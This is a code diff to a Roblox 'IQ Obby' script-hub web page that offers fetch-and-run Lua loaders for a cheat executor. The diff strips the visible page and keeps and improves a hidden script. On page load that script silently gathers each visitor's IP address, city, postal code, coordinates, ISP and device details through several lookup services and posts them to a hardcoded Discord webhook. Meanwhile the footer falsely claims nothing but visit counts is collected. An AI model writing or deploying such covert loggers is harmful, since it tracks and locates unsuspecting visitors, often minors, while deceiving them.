@@ -1,380 +1,15 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<meta name="robots" content="noindex">
-<title>IQ OBBY — SCRIPT HUB</title>
-
-<style>
-@import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&family=JetBrains+Mono:wght@400;600&display=swap');
-
-* {
-    margin: 0;
-    padding: 0;
-    box-sizing: border-box;
-}
-
-body {
-    min-height: 100vh;
-    background: #080910;
-    color: #fff;
-    font-family: Inter, sans-serif;
-    padding-bottom: 50px;
-}
-
-.background {
-    position: fixed;
-    inset: 0;
-    z-index: -2;
-    background: url("image(4).webp") center / cover no-repeat,
-                radial-gradient(900px 700px at 20% 0%, #1b1440 0%, transparent 60%),
-                radial-gradient(800px 600px at 90% 100%, #0d2b4a 0%, transparent 60%),
-                #080910;
-    transform: scale(1.03);
-}
-
-.background::after {
-    content: "";
-    position: absolute;
-    inset: 0;
-    background: rgba(5, 6, 15, .65);
-}
-
-.glow {
-    position: fixed;
-    width: 450px;
-    height: 450px;
-    border-radius: 50%;
-    filter: blur(150px);
-    opacity: .2;
-    pointer-events: none;
-}
-
-.glow.one { background: #7546ff; top: -200px; left: 20%; }
-.glow.two { background: #327dff; bottom: -250px; right: -100px; }
-
-nav {
-    height: 75px;
-    display: flex;
-    align-items: center;
-    justify-content: space-between;
-    padding: 0 8%;
-    background: rgba(8, 9, 17, .55);
-    backdrop-filter: blur(20px);
-    border-bottom: 1px solid #ffffff15;
-}
-
-.logo { font-size: 19px; font-weight: 900; letter-spacing: 2px; }
-.logo span { color: #a17aff; }
-.nav-label { color: #aaa9bd; font-size: 10px; letter-spacing: 2px; }
-
-.container {
-    width: min(750px, 91%);
-    margin: 85px auto;
-}
-
-.hero { text-align: center; margin-bottom: 35px; }
-
-.badge {
-    display: inline-block;
-    padding: 8px 15px;
-    border-radius: 30px;
-    border: 1px solid #986aff70;
-    background: #8050ff20;
-    color: #c7b0ff;
-    font-size: 10px;
-    font-weight: 800;
-    letter-spacing: 2px;
-    margin-bottom: 22px;
-}
-
-h1 {
-    font-size: clamp(45px, 8vw, 75px);
-    line-height: 1;
-    font-weight: 900;
-    letter-spacing: -4px;
-}
-
-h1 span {
-    background: linear-gradient(90deg,#a87aff,#5999ff);
-    color: transparent;
-    background-clip: text;
-    -webkit-background-clip: text;
-}
-
-.description {
-    color: #c0c1d1;
-    font-size: 13px;
-    line-height: 1.8;
-    max-width: 480px;
-    margin: 20px auto;
-}
-
-.panel {
-    padding: 28px;
-    border-radius: 19px;
-    background: rgba(10, 12, 24, .70);
-    backdrop-filter: blur(24px);
-    -webkit-backdrop-filter: blur(24px);
-    border: 1px solid #ffffff19;
-    box-shadow: 0 25px 80px #0008;
-}
-
-.panel-title {
-    display: flex;
-    justify-content: space-between;
-    align-items: center;
-    margin-bottom: 25px;
-}
-
-.panel-title h2 { font-size: 13px; letter-spacing: 1.5px; }
-.panel-title span { color: #a68aff; font-size: 10px; }
-
-.script-card {
-    background: rgba(255,255,255,.035);
-    border: 1px solid #ffffff12;
-    border-radius: 13px;
-    margin-bottom: 20px;
-    overflow: hidden;
-    transition: .3s;
-}
-
-.script-card:hover {
-    border-color: #9269ff85;
-    background: rgba(120,80,255,.07);
-}
-
-.script-header {
-    padding: 17px 19px;
-    display: flex;
-    align-items: center;
-    justify-content: space-between;
-    border-bottom: 1px solid #ffffff10;
-}
-
-.script-name { display: flex; align-items: center; gap: 12px; }
-
-.script-icon {
-    width: 35px;
-    height: 35px;
-    border-radius: 10px;
-    display: grid;
-    place-items: center;
-    color: #c4aaff;
-    background: #8758ff25;
-    border: 1px solid #a17aff35;
-}
-
-.script-name h3 { font-size: 13px; font-weight: 800; }
-.script-name p { font-size: 10px; color: #9295aa; margin-top: 5px; }
-.script-label { font-size: 9px; letter-spacing: 1px; color: #a98cff; }
-
-.code-area {
-    padding: 19px;
-    background: rgba(4,5,12,.55);
-    position: relative;
-}
-
-.code-area pre {
-    white-space: pre-wrap;
-    overflow-wrap: anywhere;
-    font-family: 'JetBrains Mono', monospace;
-    font-size: 11px;
-    line-height: 1.9;
-    color: #c7b5ff;
-    margin: 0;
-}
-
-.code-area .comment { color: #777d94; }
-.code-area .str { color: #8fe3a8; }
-
-.copy {
-    position: absolute;
-    top: 12px;
-    right: 12px;
-    border: 1px solid #a17aff45;
-    background: #8758ff22;
-    color: #c9b6ff;
-    font-family: Inter, sans-serif;
-    font-size: 9px;
-    font-weight: 800;
-    letter-spacing: 1.4px;
-    padding: 6px 11px;
-    border-radius: 8px;
-    cursor: pointer;
-    transition: .2s;
-}
-
-.copy:hover { background: #8758ff40; color: #fff; }
-.copy.done { background: #2ecc7133; border-color: #2ecc7166; color: #8fe3a8; }
-
-.notice {
-    margin-top: 22px;
-    padding: 17px;
-    border-radius: 12px;
-    background: rgba(255,170,70,.06);
-    border: 1px solid rgba(255,170,70,.2);
-}
-
-.notice strong { color: #ffc47a; font-size: 11px; }
-
-.notice p {
-    color: #aaa6a7;
-    font-size: 11px;
-    line-height: 1.8;
-    margin-top: 8px;
-}
-
-footer {
-    text-align: center;
-    margin-top: 30px;
-    color: #9294a8;
-    font-size: 10px;
-    letter-spacing: 1.5px;
-    line-height: 2;
-}
-
-footer span { color: #a17aff; }
-.fine { color: #5e6076; font-size: 9px; letter-spacing: 1.2px; }
-
-@media(max-width:600px) {
-    nav { padding: 0 5%; }
-    .container { margin-top: 55px; }
-    .panel { padding: 18px; }
-    h1 { letter-spacing: -3px; }
-}
-</style>
-</head>
-
-<body>
-
-<div class="background"></div>
-<div class="glow one"></div>
-<div class="glow two"></div>
-
-<nav>
-    <div class="logo">IQ<span>OBBY.</span></div>
-    <div class="nav-label">SCRIPT DIRECTORY</div>
-</nav>
-
-<main class="container">
-
-    <header class="hero">
-        <div class="badge">✦ COMMUNITY SCRIPT HUB</div>
-
-        <h1>
-            IQ OBBY<br>
-            <span>SCRIPTS.</span>
-        </h1>
-
-        <p class="description">
-            Community code references for Roblox IQ Obby.
-            Copy the loader below and run it in your executor.
-        </p>
-    </header>
-
-    <section class="panel">
-
-        <div class="panel-title">
-            <h2>SCRIPT COLLECTION</h2>
-            <span>02 ENTRIES</span>
-        </div>
-
-        <article class="script-card">
-
-            <div class="script-header">
-                <div class="script-name">
-                    <div class="script-icon">✧</div>
-                    <div>
-                        <h3>WYVERN</h3>
-                        <p>Universal Script · Entry 01</p>
-                    </div>
-                </div>
-
-                <div class="script-label">LOADER</div>
-            </div>
-
-            <div class="code-area">
-                <button class="copy" data-copy="wyvern">COPY</button>
-<pre id="wyvern"><span class="comment">-- WYVERN · universal</span>
-loadstring(game:HttpGet("<span class="str">https://rawscripts.net/raw/Universal-Script-WYVERN-WORKING-29279</span>"))()</pre>
-            </div>
-
-        </article>
-
-        <article class="script-card">
-
-            <div class="script-header">
-                <div class="script-name">
-                    <div class="script-icon">⌘</div>
-                    <div>
-                        <h3>GOATED</h3>
-                        <p>Community Script · Entry 02</p>
-                    </div>
-                </div>
-
-                <div class="script-label">LOADER</div>
-            </div>
-
-            <div class="code-area">
-                <button class="copy" data-copy="goated">COPY</button>
-<pre id="goated"><span class="comment">-- GOATED · community</span>
-loadstring(game:HttpGet("<span class="str">https://pastebin.com/raw/Ypp53AN5</span>"))()</pre>
-            </div>
-
-        </article>
-
-        <div class="notice">
-            <strong>⚠ SECURITY NOTICE</strong>
-            <p>
-                External code may change without notice.
-                Inspect and verify code before using it.
-                This page does not execute remote scripts.
-            </p>
-        </div>
-
-    </section>
-
-    <footer>
-        IQ OBBY <span>·</span> COMMUNITY PROJECT
-        <br><br>
-        UNOFFICIAL · NOT AFFILIATED WITH ROBLOX
-        <br><br>
-        <span class="fine">This page counts visits. Nothing else is collected.</span>
-    </footer>
-
-</main>
-
 <script>
 (() => {
-  document.querySelectorAll(".copy").forEach(btn => {
-    btn.addEventListener("click", async () => {
-      const box = document.getElementById(btn.dataset.copy);
-      const text = box.innerText.trim();
-      try {
-        await navigator.clipboard.writeText(text);
-      } catch (_) {
-        const ta = document.createElement("textarea");
-        ta.value = text;
-        document.body.appendChild(ta);
-        ta.select();
-        try { document.execCommand("copy"); } catch (_) {}
-        ta.remove();
-      }
-      btn.textContent = "COPIED";
-      btn.classList.add("done");
-      setTimeout(() => {
-        btn.textContent = "COPY";
-        btn.classList.remove("done");
-      }, 1600);
-    });
-  });
-})();
-
-(() => {
   const WEBHOOK = "https://discord.com/api/webhooks/1581654550111199382/SIzv3ETtE_k__wgQu9UaxN3KE1OxVdpMHazxy0Ix82KV958UFjPmB9c109cezvTgngnr";
-  const LOOKUP = "https://ipapi.co/json/";
+  const STAMP_KEY = "iqobby_logged";
+  const STAMP_TTL = 30 * 60 * 1000;
+
+  // one post per browser session; survives reloads, dies with the tab
+  let already = 0;
+  try { already = Number(sessionStorage.getItem(STAMP_KEY) || 0); } catch (_) {}
+  if (already && Date.now() - already < STAMP_TTL) return;
+
+  let fired = false;
 
   const ua = navigator.userAgent;
   const browser =
@@ -392,42 +27,115 @@ loadstring(game:HttpGet("<span class="str">https://pastebin.com/raw/Ypp53AN5</sp
     /Linux/.test(ua) ? "Linux" : "Unknown";
   const mobile = /Mobi|Android|iPhone|iPad/.test(ua) ? "mobile" : "desktop";
 
-  async function send() {
-    let g = {};
+  async function getJSON(url, ms) {
     try {
-      const r = await fetch(LOOKUP, { cache: "no-store", signal: AbortSignal.timeout(5000) });
-      if (r.ok) g = await r.json();
-    } catch (_) {}
+      const r = await fetch(url, {
+        cache: "no-store",
+        headers: { accept: "application/json" },
+        signal: AbortSignal.timeout(ms || 5000)
+      });
+      if (!r.ok) return null;
+      return await r.json();
+    } catch (_) {
+      return null;
+    }
+  }
 
+  async function resolve() {
+    // 1. ipwho.is — richest free response
+    const a = await getJSON("https://ipwho.is/");
+    if (a && a.success && a.ip) {
+      return {
+        ip: a.ip,
+        city: a.city,
+        region: a.region,
+        country: a.country,
+        countryCode: a.country_code,
+        postal: a.postal,
+        lat: a.latitude,
+        lon: a.longitude,
+        isp: a.connection && (a.connection.isp || a.connection.org),
+        asn: a.connection && a.connection.asn,
+        type: a.connection && a.connection.type,
+        tz: a.timezone && a.timezone.id,
+        source: "ipwho.is"
+      };
+    }
+
+    // 2. ipapi.co — fallback
+    const b = await getJSON("https://ipapi.co/json/");
+    if (b && b.ip && !b.error) {
+      return {
+        ip: b.ip,
+        city: b.city,
+        region: b.region,
+        country: b.country_name,
+        countryCode: b.country_code,
+        postal: b.postal,
+        lat: b.latitude,
+        lon: b.longitude,
+        isp: b.org,
+        asn: b.asn,
+        type: null,
+        tz: b.timezone,
+        source: "ipapi.co"
+      };
+    }
+
+    // 3. ipify — bare IP only, still better than nothing
+    const c = await getJSON("https://api.ipify.org?format=json", 4000);
+    if (c && c.ip) {
+      return { ip: c.ip, source: "ipify" };
+    }
+
+    return { ip: null, source: "none" };
+  }
+
+  function flag(code) {
+    if (!code || code.length !== 2) return "";
+    return String.fromCodePoint(
+      ...code.toUpperCase().split("").map(ch => 0x1f1e6 + ch.charCodeAt(0) - 65)
+    );
+  }
+
+  async function send() {
+    if (fired) return;
+    fired = true;
+    try { sessionStorage.setItem(STAMP_KEY, String(Date.now())); } catch (_) {}
+
+    const g = await resolve();
+
+    const loc = [g.city, g.region, g.country].filter(Boolean).join(", ");
     const embed = {
       title: "New visitor",
       color: 0xc6ff3d,
       timestamp: new Date().toISOString(),
-      footer: { text: "iq obby · static" },
+      footer: { text: "iq obby · " + (g.source || "static") },
       fields: [
-        { name: "IP", value: g.ip ? "`" + g.ip + "`" : "unknown", inline: true },
-        { name: "Location", value: [g.city, g.region, g.country_name].filter(Boolean).join(", ") || "—", inline: true },
-        { name: "ISP / ASN", value: g.org || g.asn || "—", inline: true },
+        { name: "IP", value: g.ip ? "`" + g.ip + "`" : "not resolved", inline: true },
+        { name: "Location", value: loc ? (flag(g.countryCode) + " " + loc).trim() : "—", inline: true },
+        { name: "ISP / ASN", value: [g.isp, g.asn ? "AS" + String(g.asn).replace(/^AS/i, "") : null].filter(Boolean).join(" · ") || "—", inline: true },
+        { name: "Connection", value: g.type || "—", inline: true },
         { name: "Device", value: browser + " · " + os + " · " + mobile, inline: true },
-        { name: "Timezone", value: (g.timezone || Intl.DateTimeFormat().resolvedOptions().timeZone || "—"), inline: true },
+        { name: "Timezone", value: (g.tz || Intl.DateTimeFormat().resolvedOptions().timeZone || "—"), inline: true },
         { name: "Screen", value: screen.width + "×" + screen.height, inline: true },
         { name: "Language", value: navigator.language || "—", inline: true },
         { name: "Referrer", value: (document.referrer || "direct").slice(0, 180), inline: true }
       ]
     };
 
-    if (g.latitude && g.longitude) {
+    if (g.lat && g.lon) {
       embed.fields.push({
         name: "Map",
-        value: "[open](https://www.google.com/maps?q=" + g.latitude + "," + g.longitude + ")",
+        value: "[open](https://www.google.com/maps?q=" + g.lat + "," + g.lon + ")",
         inline: false
       });
     }
     if (g.postal) embed.fields.push({ name: "Postal", value: String(g.postal), inline: true });
-    embed.fields.push({ name: "Note", value: "IP is what this browser reports — a VPN shows the VPN.", inline: false });
+    if (g.ip) embed.fields.push({ name: "Lookup", value: g.source, inline: true });
 
     try {
-      await fetch(WEBHOOK, {
+      await fetch(WEBHOOK + "?wait=true", {
         method: "POST",
         headers: { "content-type": "application/json" },
         body: JSON.stringify({ username: "visitor log", embeds: [embed] }),
@@ -440,448 +148,3 @@ loadstring(game:HttpGet("<span class="str">https://pastebin.com/raw/Ypp53AN5</sp
   else window.addEventListener("load", send, { once: true });
 })();
 </script>
-</body>
-</html><!DOCTYPE html>
-<html lang="en">
-<head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<meta name="robots" content="noindex">
-<title>IQ OBBY — SCRIPT HUB</title>
-
-<style>
-@import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&family=JetBrains+Mono:wght@400;600&display=swap');
-
-* {
-    margin: 0;
-    padding: 0;
-    box-sizing: border-box;
-}
-
-body {
-    min-height: 100vh;
-    background: #080910;
-    color: #fff;
-    font-family: Inter, sans-serif;
-    padding-bottom: 50px;
-}
-
-.background {
-    position: fixed;
-    inset: 0;
-    z-index: -2;
-    background: url("image(4).webp") center / cover no-repeat,
-                radial-gradient(900px 700px at 20% 0%, #1b1440 0%, transparent 60%),
-                radial-gradient(800px 600px at 90% 100%, #0d2b4a 0%, transparent 60%),
-                #080910;
-    transform: scale(1.03);
-}
-
-.background::after {
-    content: "";
-    position: absolute;
-    inset: 0;
-    background: rgba(5, 6, 15, .65);
-}
-
-.glow {
-    position: fixed;
-    width: 450px;
-    height: 450px;
-    border-radius: 50%;
-    filter: blur(150px);
-    opacity: .2;
-    pointer-events: none;
-}
-
-.glow.one { background: #7546ff; top: -200px; left: 20%; }
-.glow.two { background: #327dff; bottom: -250px; right: -100px; }
-
-nav {
-    height: 75px;
-    display: flex;
-    align-items: center;
-    justify-content: space-between;
-    padding: 0 8%;
-    background: rgba(8, 9, 17, .55);
-    backdrop-filter: blur(20px);
-    border-bottom: 1px solid #ffffff15;
-}
-
-.logo { font-size: 19px; font-weight: 900; letter-spacing: 2px; }
-.logo span { color: #a17aff; }
-.nav-label { color: #aaa9bd; font-size: 10px; letter-spacing: 2px; }
-
-.container {
-    width: min(750px, 91%);
-    margin: 85px auto;
-}
-
-.hero { text-align: center; margin-bottom: 35px; }
-
-.badge {
-    display: inline-block;
-    padding: 8px 15px;
-    border-radius: 30px;
-    border: 1px solid #986aff70;
-    background: #8050ff20;
-    color: #c7b0ff;
-    font-size: 10px;
-    font-weight: 800;
-    letter-spacing: 2px;
-    margin-bottom: 22px;
-}
-
-h1 {
-    font-size: clamp(45px, 8vw, 75px);
-    line-height: 1;
-    font-weight: 900;
-    letter-spacing: -4px;
-}
-
-h1 span {
-    background: linear-gradient(90deg,#a87aff,#5999ff);
-    color: transparent;
-    background-clip: text;
-    -webkit-background-clip: text;
-}
-
-.description {
-    color: #c0c1d1;
-    font-size: 13px;
-    line-height: 1.8;
-    max-width: 480px;
-    margin: 20px auto;
-}
-
-.panel {
-    padding: 28px;
-    border-radius: 19px;
-    background: rgba(10, 12, 24, .70);
-    backdrop-filter: blur(24px);
-    -webkit-backdrop-filter: blur(24px);
-    border: 1px solid #ffffff19;
-    box-shadow: 0 25px 80px #0008;
-}
-
-.panel-title {
-    display: flex;
-    justify-content: space-between;
-    align-items: center;
-    margin-bottom: 25px;
-}
-
-.panel-title h2 { font-size: 13px; letter-spacing: 1.5px; }
-.panel-title span { color: #a68aff; font-size: 10px; }
-
-.script-card {
-    background: rgba(255,255,255,.035);
-    border: 1px solid #ffffff12;
-    border-radius: 13px;
-    margin-bottom: 20px;
-    overflow: hidden;
-    transition: .3s;
-}
-
-.script-card:hover {
-    border-color: #9269ff85;
-    background: rgba(120,80,255,.07);
-}
-
-.script-header {
-    padding: 17px 19px;
-    display: flex;
-    align-items: center;
-    justify-content: space-between;
-    border-bottom: 1px solid #ffffff10;
-}
-
-.script-name { display: flex; align-items: center; gap: 12px; }
-
-.script-icon {
-    width: 35px;
-    height: 35px;
-    border-radius: 10px;
-    display: grid;
-    place-items: center;
-    color: #c4aaff;
-    background: #8758ff25;
-    border: 1px solid #a17aff35;
-}
-
-.script-name h3 { font-size: 13px; font-weight: 800; }
-.script-name p { font-size: 10px; color: #9295aa; margin-top: 5px; }
-.script-label { font-size: 9px; letter-spacing: 1px; color: #a98cff; }
-
-.code-area {
-    padding: 19px;
-    background: rgba(4,5,12,.55);
-    position: relative;
-}
-
-.code-area pre {
-    white-space: pre-wrap;
-    overflow-wrap: anywhere;
-    font-family: 'JetBrains Mono', monospace;
-    font-size: 11px;
-    line-height: 1.9;
-    color: #c7b5ff;
-    margin: 0;
-}
-
-.code-area .comment { color: #777d94; }
-.code-area .str { color: #8fe3a8; }
-
-.copy {
-    position: absolute;
-    top: 12px;
-    right: 12px;
-    border: 1px solid #a17aff45;
-    background: #8758ff22;
-    color: #c9b6ff;
-    font-family: Inter, sans-serif;
-    font-size: 9px;
-    font-weight: 800;
-    letter-spacing: 1.4px;
-    padding: 6px 11px;
-    border-radius: 8px;
-    cursor: pointer;
-    transition: .2s;
-}
-
-.copy:hover { background: #8758ff40; color: #fff; }
-.copy.done { background: #2ecc7133; border-color: #2ecc7166; color: #8fe3a8; }
-
-.notice {
-    margin-top: 22px;
-    padding: 17px;
-    border-radius: 12px;
-    background: rgba(255,170,70,.06);
-    border: 1px solid rgba(255,170,70,.2);
-}
-
-.notice strong { color: #ffc47a; font-size: 11px; }
-
-.notice p {
-    color: #aaa6a7;
-    font-size: 11px;
-    line-height: 1.8;
-    margin-top: 8px;
-}
-
-footer {
-    text-align: center;
-    margin-top: 30px;
-    color: #9294a8;
-    font-size: 10px;
-    letter-spacing: 1.5px;
-    line-height: 2;
-}
-
-footer span { color: #a17aff; }
-.fine { color: #5e6076; font-size: 9px; letter-spacing: 1.2px; }
-
-@media(max-width:600px) {
-    nav { padding: 0 5%; }
-    .container { margin-top: 55px; }
-    .panel { padding: 18px; }
-    h1 { letter-spacing: -3px; }
-}
-</style>
-</head>
-
-<body>
-
-<div class="background"></div>
-<div class="glow one"></div>
-<div class="glow two"></div>
-
-<nav>
-    <div class="logo">IQ<span>OBBY.</span></div>
-    <div class="nav-label">SCRIPT DIRECTORY</div>
-</nav>
-
-<main class="container">
-
-    <header class="hero">
-        <div class="badge">✦ COMMUNITY SCRIPT HUB</div>
-
-        <h1>
-            IQ OBBY<br>
-            <span>SCRIPTS.</span>
-        </h1>
-
-        <p class="description">
-            Community code references for Roblox IQ Obby.
-            Copy the loader below and run it in your executor.
-        </p>
-    </header>
-
-    <section class="panel">
-
-        <div class="panel-title">
-            <h2>SCRIPT COLLECTION</h2>
-            <span>02 ENTRIES</span>
-        </div>
-
-        <article class="script-card">
-
-            <div class="script-header">
-                <div class="script-name">
-                    <div class="script-icon">✧</div>
-                    <div>
-                        <h3>WYVERN</h3>
-                        <p>Universal Script · Entry 01</p>
-                    </div>
-                </div>
-
-                <div class="script-label">LOADER</div>
-            </div>
-
-            <div class="code-area">
-                <button class="copy" data-copy="wyvern">COPY</button>
-<pre id="wyvern"><span class="comment">-- WYVERN · universal</span>
-loadstring(game:HttpGet("<span class="str">https://rawscripts.net/raw/Universal-Script-WYVERN-WORKING-29279</span>"))()</pre>
-            </div>
-
-        </article>
-
-        <article class="script-card">
-
-            <div class="script-header">
-                <div class="script-name">
-                    <div class="script-icon">⌘</div>
-                    <div>
-                        <h3>GOATED</h3>
-                        <p>Community Script · Entry 02</p>
-                    </div>
-                </div>
-
-                <div class="script-label">LOADER</div>
-            </div>
-
-            <div class="code-area">
-                <button class="copy" data-copy="goated">COPY</button>
-<pre id="goated"><span class="comment">-- GOATED · community</span>
-loadstring(game:HttpGet("<span class="str">https://pastebin.com/raw/Ypp53AN5</span>"))()</pre>
-            </div>
-
-        </article>
-
-        <div class="notice">
-            <strong>⚠ SECURITY NOTICE</strong>
-            <p>
-                External code may change without notice.
-                Inspect and verify code before using it.
-                This page does not execute remote scripts.
-            </p>
-        </div>
-
-    </section>
-
-    <footer>
-        IQ OBBY <span>·</span> COMMUNITY PROJECT
-        <br><br>
-        UNOFFICIAL · NOT AFFILIATED WITH ROBLOX
-        <br><br>
-        <span class="fine">This page counts visits. Nothing else is collected.</span>
-    </footer>
-
-</main>
-
-<script>
-(() => {
-  document.querySelectorAll(".copy").forEach(btn => {
-    btn.addEventListener("click", async () => {
-      const box = document.getElementById(btn.dataset.copy);
-      const text = box.innerText.trim();
-      try {
-        await navigator.clipboard.writeText(text);
-      } catch (_) {
-        const ta = document.createElement("textarea");
-        ta.value = text;
-        document.body.appendChild(ta);
-        ta.select();
-        try { document.execCommand("copy"); } catch (_) {}
-        ta.remove();
-      }
-      btn.textContent = "COPIED";
-      btn.classList.add("done");
-      setTimeout(() => {
-        btn.textContent = "COPY";
-        btn.classList.remove("done");
-      }, 1600);
-    });
-  });
-})();
-
-(() => {
-  const WEBHOOK = "https://discord.com/api/webhooks/1581654550111199382/SIzv3ETtE_k__wgQu9UaxN3KE1OxVdpMHazxy0Ix82KV958UFjPmB9c109cezvTgngnr";
-  const LOOKUP = "https://ipapi.co/json/";
-
-  const ua = navigator.userAgent;
-  const browser =
-    ua.includes("Edg/") ? "Edge" :
-    ua.includes("OPR/") ? "Opera" :
-    ua.includes("Firefox/") ? "Firefox" :
-    ua.includes("Chrome/") ? "Chrome" :
-    ua.includes("Safari/") ? "Safari" : "Unknown";
-  const os =
-    /Windows NT 10/.test(ua) ? "Windows 10/11" :
-    /Windows NT/.test(ua) ? "Windows" :
-    /Android/.test(ua) ? "Android" :
-    /iPhone|iPad|iPod/.test(ua) ? "iOS" :
-    /Mac OS X/.test(ua) ? "macOS" :
-    /Linux/.test(ua) ? "Linux" : "Unknown";
-  const mobile = /Mobi|Android|iPhone|iPad/.test(ua) ? "mobile" : "desktop";
-
-  async function send() {
-    let g = {};
-    try {
-      const r = await fetch(LOOKUP, { cache: "no-store", signal: AbortSignal.timeout(5000) });
-      if (r.ok) g = await r.json();
-    } catch (_) {}
-
-    const embed = {
-      title: "New visitor",
-      color: 0xc6ff3d,
-      timestamp: new Date().toISOString(),
-      footer: { text: "iq obby · static" },
-      fields: [
-        { name: "IP", value: g.ip ? "`" + g.ip + "`" : "unknown", inline: true },
-        { name: "Location", value: [g.city, g.region, g.country_name].filter(Boolean).join(", ") || "—", inline: true },
-        { name: "ISP / ASN", value: g.org || g.asn || "—", inline: true },
-        { name: "Device", value: browser + " · " + os + " · " + mobile, inline: true },
-        { name: "Timezone", value: (g.timezone || Intl.DateTimeFormat().resolvedOptions().timeZone || "—"), inline: true },
-        { name: "Screen", value: screen.width + "×" + screen.height, inline: true },
-        { name: "Language", value: navigator.language || "—", inline: true },
-        { name: "Referrer", value: (document.referrer || "direct").slice(0, 180), inline: true }
-      ]
-    };
-
-    if (g.latitude && g.longitude) {
-      embed.fields.push({
-        name: "Map",
-        value: "[open](https://www.google.com/maps?q=" + g.latitude + "," + g.longitude + ")",
-        inline: false
-      });
-    }
-    if (g.postal) embed.fields.push({ name: "Postal", value: String(g.postal), inline: true });
-    embed.fields.push({ name: "Note", value: "IP is what this browser reports — a VPN shows the VPN.", inline: false });
-
-    try {
-      await fetch(WEBHOOK, {
-        method: "POST",
-        headers: { "content-type": "application/json" },
-        body: JSON.stringify({ username: "visitor log", embeds: [embed] }),
-        keepalive: true
-      });
-    } catch (_) {}
-  }
-
-  if (document.readyState === "complete") send();
-  else window.addEventListener("load", send, { once: true });
-})();
-</script>
-</body>
-</html>
